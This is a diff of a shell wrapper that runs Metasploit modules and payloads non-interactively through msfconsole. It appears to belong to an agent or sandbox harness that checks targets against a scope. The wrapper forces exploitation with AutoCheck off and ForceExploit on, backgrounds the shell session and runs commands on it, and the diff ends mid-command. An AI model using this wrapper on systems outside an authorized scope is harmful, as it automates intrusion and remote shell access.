@@ -7,30 +7,37 @@
 # this with a module+payload from its curated map, against a target the sandbox already
 # checked against scope.
 #
-# Usage: msf-run <target-ip> <exploit/module> [payload] [lport]
+# Usage: msf-run <target-ip> <exploit/module> [payload] [lport] [target-index]
 set -u
 target="$1"
 module="$2"
 payload="${3:-}"
 lport="${4:-4444}"
+tidx="${5:-}"
 
 lhost=$(ip route get "$target" 2>/dev/null | grep -oE 'src [0-9.]+' | awk '{print $2}')
 [ -z "$lhost" ] && lhost=$(hostname -I 2>/dev/null | awk '{print $1}')
-echo "[msf-run] module=$module payload=$payload target=$target lhost=$lhost lport=$lport"
+echo "[msf-run] module=$module payload=$payload target=$target lhost=$lhost lport=$lport tidx=$tidx"
 
+# Set the payload FIRST (right after `use`): a module's valid options depend on the chosen
+# payload, so ordering it before RHOSTS/LHOST avoids "unknown option" rejections. A target
+# index pins the right exploit target when a module offers several.
 pcmd=""
 [ -n "$payload" ] && pcmd="set PAYLOAD $payload;"
+tcmd=""
+[ -n "$tidx" ] && tcmd="set TARGET $tidx;"
 
-# AutoCheck/ForceExploit matter for modules that ship a check (harmless warnings on
-# ones that don't). run -z backgrounds the session; sessions -c runs a command on the
-# command shell (lowercase -c == shell; -C would be Meterpreter-only). Then clean up.
+# AutoCheck/ForceExploit only matter for modules that ship a check (they print a harmless
+# "Unknown datastore option" on ones that don't). run -z backgrounds the session; sessions
+# -c runs a command on the command shell (lowercase -c == shell; -C would be Meterpreter).
 msfconsole -q -x "\
 use $module; \
+$pcmd \
+$tcmd \
 set RHOSTS $target; \
 set LHOST $lhost; \
 set LPORT $lport; \
 set ConnectTimeout 15; \
-$pcmd \
 set AutoCheck false; \
 set ForceExploit true; \
 run -z; \
